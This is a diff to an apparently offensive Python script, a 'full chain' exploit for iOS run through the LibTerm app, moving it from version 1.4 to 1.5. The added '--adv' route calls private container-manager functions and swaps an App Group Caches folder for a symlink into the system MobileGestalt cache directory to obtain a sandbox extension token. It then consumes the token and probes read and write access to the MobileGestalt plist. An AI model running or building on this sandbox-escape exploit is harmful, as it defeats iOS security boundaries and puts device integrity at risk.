@@ -1,8 +1,9 @@
 #!/usr/bin/env python3
 # hotd0g full chain for iOS / LibTerm.
-# v1.4: raw libxpc NSXPC wire + Library LocalStorage fid route + --probe.
+# v1.5: + --adv splork legacy App Group symlink route to SystemGroup MobileGestalt Caches.
 # Usage:  python3 hotd0g_full.py --version
 #         python3 hotd0g_full.py --probe
+#         python3 hotd0g_full.py --adv
 #         python3 hotd0g_full.py [target]
 
 import ctypes
@@ -10,7 +11,7 @@ import os
 import sys
 import threading
 
-VERSION = "1.4"
+VERSION = "1.5"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
@@ -177,6 +178,14 @@ libxpc.xpc_connection_send_message_with_reply_sync.restype = c_void
 libxpc.xpc_connection_send_message_with_reply_sync.argtypes = [c_void, c_void]
 libxpc.xpc_copy_description.restype = ctypes.c_char_p
 libxpc.xpc_copy_description.argtypes = [c_void]
+libxpc.xpc_array_create.restype = c_void
+libxpc.xpc_array_create.argtypes = [c_void, ctypes.c_size_t]
+libxpc.xpc_array_append_value.restype = None
+libxpc.xpc_array_append_value.argtypes = [c_void, c_void]
+libxpc.xpc_string_create.restype = c_void
+libxpc.xpc_string_create.argtypes = [ctypes.c_char_p]
+libxpc.xpc_release.restype = None
+libxpc.xpc_release.argtypes = [c_void]
 
 # no-op event handler block: invoke = _Block_release, which is a no-op on a global block
 LS = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
@@ -469,6 +478,120 @@ def consume(scope):
     log("    sandbox_extension_consume ->", h)
     return h
 
+
+# ================= optional route: SystemGroup MobileGestalt (splork) =================
+if "--adv" in sys.argv[1:]:
+    MG_CACHES = "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches"
+    try:
+        CM = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
+    except OSError as ex:
+        sys.exit("[!] containermanager: %r" % (ex,))
+    CM.container_query_create.restype = c_void
+    CM.container_query_create.argtypes = []
+    CM.container_query_free.argtypes = [c_void]
+    CM.container_query_set_class.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_set_group_identifiers.argtypes = [c_void, c_void]
+    CM.container_query_operation_set_part.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_operation_set_flags.argtypes = [c_void, ctypes.c_uint64]
+    CM.container_query_get_single_result.restype = c_void
+    CM.container_query_get_single_result.argtypes = [c_void]
+    CM.container_object_get_path.restype = ctypes.c_char_p
+    CM.container_object_get_path.argtypes = [c_void]
+    CM.container_copy_sandbox_token.restype = c_void
+    CM.container_copy_sandbox_token.argtypes = [c_void]
+    libc = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
+    libc.free.argtypes = [c_void]
+
+    def _group_array(g):
+        arr = libxpc.xpc_array_create(None, 0)
+        st = libxpc.xpc_string_create(g.encode())
+        libxpc.xpc_array_append_value(arr, st)
+        return arr
+
+    def _query(g, part, flags):
+        q = CM.container_query_create()
+        if not q:
+            return None, None
+        CM.container_query_set_class(q, 7)
+        CM.container_query_set_group_identifiers(q, _group_array(g))
+        CM.container_query_operation_set_part(q, part)
+        CM.container_query_operation_set_flags(q, flags)
+        res = CM.container_query_get_single_result(q)
+        path = None
+        if res:
+            pp = CM.container_object_get_path(res)
+            if pp:
+                path = pp.decode("utf-8", "replace")
+        tok = None
+        if res:
+            tp = CM.container_copy_sandbox_token(res)
+            if tp:
+                tok = ctypes.string_at(tp).decode("utf-8", "replace")
+                libc.free(tp)
+        CM.container_query_free(q)
+        return path, tok
+
+    groups = ["group.libterm", "group.libtermbin"]
+    chosen = None
+    for g in groups:
+        path, _ = _query(g, 0, 0x900000001)
+        log("[*] app group", g, "container:", path)
+        if path:
+            chosen = (g, path)
+            break
+    if not chosen:
+        sys.exit("[-] no App Group container found")
+    g, container = chosen
+    caches = container + "/Library/Caches"
+    backup = caches + ".hotd0g_bak"
+    token = None
+    try:
+        try:
+            os.makedirs(container + "/Library", exist_ok=True)
+        except Exception as ex:
+            log("[!] mkdir Library:", repr(ex))
+        if os.path.islink(caches):
+            os.unlink(caches)
+        if not os.path.exists(caches):
+            os.makedirs(caches)
+        if os.path.exists(backup):
+            log("[!] backup already exists:", backup)
+        else:
+            os.rename(caches, backup)
+            os.symlink(MG_CACHES, caches)
+            log("[*] Caches symlink installed ->", MG_CACHES)
+            for flags in (0x8100000000, 0x0900000000, 0x0800000000):
+                path, tok = _query(g, 3, flags)
+                log("[*] query flags=0x%x path=%s token=%s" % (
+                    flags, path, "yes" if tok else "no"))
+                if tok:
+                    log("[*] token path:", next((p for p in tok.split(";") if p.startswith("/")), "?"))
+                    log("[*] token preview:", tok[:200])
+                    token = tok
+                    break
+    finally:
+        try:
+            if os.path.islink(caches):
+                os.unlink(caches)
+            if os.path.exists(backup) and not os.path.exists(caches):
+                os.rename(backup, caches)
+                log("[*] restored original Caches")
+        except Exception as ex:
+            log("[!] restore error:", repr(ex))
+    if not token:
+        sys.exit("[-] no token from container_query")
+    h = _consume(token.encode()) if _consume else -1
+    log("[*] advance consume handle:", h)
+    log("[*] MG caches exists=%s readable=%s writable=%s" % (
+        os.path.exists(MG_CACHES), os.access(MG_CACHES, os.R_OK),
+        os.access(MG_CACHES, os.W_OK)))
+    try:
+        log("[+] MG caches listdir:", os.listdir(MG_CACHES)[:10])
+        pl = MG_CACHES + "/com.apple.MobileGestalt.plist"
+        log("[*] plist exists:", os.path.exists(pl), "size:", os.path.getsize(pl) if os.path.exists(pl) else -1)
+    except Exception as ex:
+        log("[-] MG listdir:", repr(ex))
+    sys.exit(0)
 
 # ================= phase 1: control =================
 log("\n===== STAGE 1: control getVoiceShortcutsWithCompletion: =====")
